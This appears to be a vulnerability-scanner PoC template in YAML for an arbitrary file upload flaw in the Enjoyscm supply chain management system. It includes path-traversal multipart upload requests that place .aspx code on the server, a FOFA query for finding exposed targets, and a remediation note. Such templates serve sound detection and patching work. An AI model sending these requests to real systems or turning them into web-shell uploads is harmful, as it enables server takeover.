@@ -1,0 +1,150 @@
+Id:
+VulnIde: 'vuln-Tss-6896'
+Name: 'E4-1Enjoyscm-供应链管理系统-文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/File/UploadFile'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: multipart/form-data; boundary=---------------------------21909179191068471382830692394
+    PostData: |-
+      -----------------------------21909179191068471382830692394
+      Content-Disposition: form-data; name="file"; filename="../../../a.aspx"
+      Content-Type: image/jpeg
+      <% Response.Write("Hello, World") %>
+      -----------------------------21909179191068471382830692394
+      Content-Disposition: form-data; name="action"
+      unloadfile
+      -----------------------------21909179191068471382830692394
+      Content-Disposition: form-data; name="filepath"
+      -----------------------------21909179191068471382830692394
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/ImportData/UploadFile'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:99.0) Gecko/20100101 Firefox/99.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      X-Requested-With: XMLHttpRequest
+      Content-Type: multipart/form-data; boundary=----21909179191068471382830692394
+    PostData: |-
+      ------21909179191068471382830692394
+      Content-Disposition: form-data; name="file"; filename="../../../1.aspx"
+      Content-Type: image/jpeg
+      <%@Page Language="C#"%><%Response.Write("hello");System.IO.File.Delete(Request.PhysicalPath);%>
+      ------21909179191068471382830692394--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】E4-1Enjoyscm-供应链管理系统-文件上传
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EE4-1Enjoyscm-供应链管理系统-文件上传%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3Eenjoyscm供应链管理系统 UploadFile接口处存在任意文件上传漏洞，攻击者可上传恶意木马获取服务器权限。%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3Ebody="供应商网上服务厅"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload1：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /File/UploadFile HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Type: multipart/form-data; boundary=---------------------------21909179191068471382830692394
+  Accept-Encoding: gzip
+  -----------------------------21909179191068471382830692394
+  Content-Disposition: form-data; name="file"; filename="../../../a.aspx"
+  Content-Type: image/jpeg
+  <% Response.Write("Hello, World") %>
+  -----------------------------21909179191068471382830692394
+  Content-Disposition: form-data; name="action"
+  unloadfile
+  -----------------------------21909179191068471382830692394
+  Content-Disposition: form-data; name="filepath"
+  -----------------------------21909179191068471382830692394
+  %3C/pre%3E
+  %3Cp%3E效果图:%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/17259707362251
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-16839）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116839
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970736225173.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970737887874.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970737803601.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: E4-1Enjoyscm-供应链管理系统-文件上传
+    Description: |
+      【语料描述】E4-1Enjoyscm-供应链管理系统-文件上传
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EE4-1Enjoyscm-供应链管理系统-文件上传%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3Eenjoyscm供应链管理系统 UploadFile接口处存在任意文件上传漏洞，攻击者可上传恶意木马获取服务器权限。%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3Ebody="供应商网上服务厅"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload1：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /File/UploadFile HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: multipart/form-data; boundary=---------------------------21909179191068471382830692394
+      Accept-Encoding: gzip
+      -----------------------------21909179191068471382830692394
+      Content-Disposition: form-data; name="file"; filename="../../../a.aspx"
+      Content-Type: image/jpeg
+      <% Response.Write("Hello, World") %>
+      -----------------------------21909179191068471382830692394
+      Content-Disposition: form-data; name="action"
+      unloadfile
+      -----------------------------21909179191068471382830692394
+      Content-Disposition: form-data; name="filepath"
+      -----------------------------21909179191068471382830692394
+      %3C/pre%3E
+      %3Cp%3E效果图:%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/17259707362251
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-16839）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-16839)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-16839). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
